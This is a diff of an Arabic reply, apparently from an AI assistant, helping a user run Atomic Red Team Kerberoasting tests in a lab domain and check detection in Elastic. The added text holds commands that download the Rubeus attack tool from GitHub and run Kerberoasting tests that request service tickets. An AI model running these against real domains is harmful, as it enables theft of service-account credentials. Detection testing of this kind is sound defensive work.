@@ -1,40 +1,73 @@
-ممتاز، هذه النتيجة **مهمة جداً** وتوضح سبباً جديداً ومحدداً.
+الآن الصورة أوضحت السببين بدقة:
 
-### تحليل نتيجة Kerberoasting (T1558.003 - Test 5):
-الاختبار استخدم PowerShell `KerberosRequestorSecurityToken`، لكنه فشل في الاتصال بـ LDAP:
-- `Ldap Error(0x51 -- Server Down): ldap_connect`
-- `Failed to retrieve DN for domain "%USERDNSDOMAIN%": 0x00000051`
-- `Ldap Error(0x31 -- Invalid Credentials): ldap_bind_sW`
+### 1. `%USERDNSDOMAIN%` فارغ
+- `$env:USERDOMAIN` = `CLIENT01` (وهذا هو اسم الجهاز، وليس الدومين).
+- `$env:USERDNSDOMAIN` **فارغ تماماً**.
+- هذا يفسر لماذا فشل الاختبار رقم 5 (PowerShell) في الاتصال بـ LDAP.
 
-**التفسير:**
-- المتغير البيئي `%USERDNSDOMAIN%` غير معرّف في جلسة PowerShell الحالية، لذلك فشل الاختبار في تحديد الدومين.
-- حتى لو تم تحديد الدومين، فإن `Invalid Credentials` يعني أن الاختبار لا يملك بيانات اعتماد صالحة للاتصال بـ LDAP (لأنه يعمل في سياق مستخدم غير مصرح له بقراءة الـ SPNs).
-- **التصنيف الصحيح:** **Failed Execution (Environment/Prerequisite Issue)** — ليس حظراً من Antivirus، ولا نجاحاً.
-
-### ما يجب فعله الآن:
-
-#### 1. التحقق من المتغير البيئي (على CLIENT01):
+**الحل:** تعيين المتغير يدوياً في الجلسة:
 ```powershell
-$env:USERDNSDOMAIN
-$env:USERDOMAIN
+$env:USERDNSDOMAIN = "spr320.test"
 ```
-**📸 التقط سكرين شوت** للنتيجة. إذا كان `USERDNSDOMAIN` فارغاً، فهذا يفسر الخطأ.
-
-#### 2. تجربة الاختبار البديل (Test 6 - WinPwn Kerberoasting):
+ثم إعادة اختبار Test 5:
 ```powershell
-Invoke-AtomicTest T1558.003 -TestNumbers 6 -TimeoutSeconds 300
+Invoke-AtomicTest T1558.003 -TestNumbers 5 -TimeoutSeconds 300
 ```
-**📸 التقط سكرين شوت** للنتيجة.
 
-#### 3. التحقق من وجود Rubeus (Test 2):
+### 2. اختبار Rubeus (Test 2) فشل لأن Rubeus غير موجود
+الرسالة:
+```
+'C:\AtomicRedTeam\atomics\..\ExternalPayloads\rubeus.exe' is not recognized
+```
+هذا يعني أن Atomic Red Team يتوقع وجود `rubeus.exe` في مجلد `ExternalPayloads`، لكنه غير موجود. هذا **فشل في المتطلبات الأساسية** (الملف الخارجي ناقص)، وليس حظراً من الديفندر.
+
+**الحل:** تحميل Rubeus إلى المجلد الصحيح:
+```powershell
+# إنشاء المجلد إذا لم يكن موجوداً
+New-Item -ItemType Directory -Force -Path "C:\AtomicRedTeam\ExternalPayloads" | Out-Null
+
+# تحميل Rubeus (نسخة 64-bit)
+Invoke-WebRequest -Uri "https://github.com/rubeus-ghostpack/Rubeus/raw/master/Rubeus.exe" -OutFile "C:\AtomicRedTeam\ExternalPayloads\rubeus.exe"
+
+# التحقق
+Test-Path "C:\AtomicRedTeam\ExternalPayloads\rubeus.exe"
+```
+ثم إعادة Test 2:
 ```powershell
 Invoke-AtomicTest T1558.003 -TestNumbers 2 -TimeoutSeconds 300
 ```
-**📸 التقط سكرين شوت** للنتيجة.
+
+### 3. اختبار WinPwn (Test 6) حظره الديفندر
+الرسالة:
+```
+This script contains malicious content and has been blocked by your antivirus software.
+```
+هذا **حظر حقيقي من Microsoft Defender** (وهو دليل صحيح على الحماية، لكنه ليس نجاحاً للهجوم). لا نحتاج لتجاوزه — سنستخدم Rubeus بدلاً منه.
+
+### 4. اختبار Test 5 بعد تعيين `USERDNSDOMAIN`
+هذا هو الأهم. بعد تعيين المتغير، يجب أن يتصل الاختبار بـ LDAP ويطلب التذاكر. إذا نجح، ستظهر رسائل مثل:
+```
+[*] Requesting ticket for SPN: ...
+```
+والتقط سكرين شوت.
 
 ---
 
-### بخصوص Password Spraying:
-في الصورة السابقة، الاختبار نُفذ الساعة **7:57:49 PM** (وليس 7:44). نحتاج إلى التحقق في Elastic عن أحداث بين **7:57 و 7:58 PM**. لكن بما أنك الآن في CLIENT01، دعنا نكمل اختبارات Kerberoasting أولاً، ثم نعود إلى Elastic لنتحقق من كلا الاختبارين معاً.
+### الخلاصة (نفذ بالترتيب):
 
-**نفذ الأوامر 1 و 2 و 3 وأرسل الصور.**
+```powershell
+# 1. تعيين الدومين
+$env:USERDNSDOMAIN = "spr320.test"
+
+# 2. إعادة Test 5 (PowerShell Kerberoasting)
+Invoke-AtomicTest T1558.003 -TestNumbers 5 -TimeoutSeconds 300
+
+# 3. تحميل Rubeus
+New-Item -ItemType Directory -Force -Path "C:\AtomicRedTeam\ExternalPayloads" | Out-Null
+Invoke-WebRequest -Uri "https://github.com/rubeus-ghostpack/Rubeus/raw/master/Rubeus.exe" -OutFile "C:\AtomicRedTeam\ExternalPayloads\rubeus.exe"
+
+# 4. إعادة Test 2 (Rubeus Kerberoasting)
+Invoke-AtomicTest T1558.003 -TestNumbers 2 -TimeoutSeconds 300
+```
+
+**📸 التقط سكرين شوت لكل خطوة.** إذا نجح Test 5 أو Test 2، سنبحث في Elastic عن `event.code : 4769` في النافذة الزمنية الدقيقة.
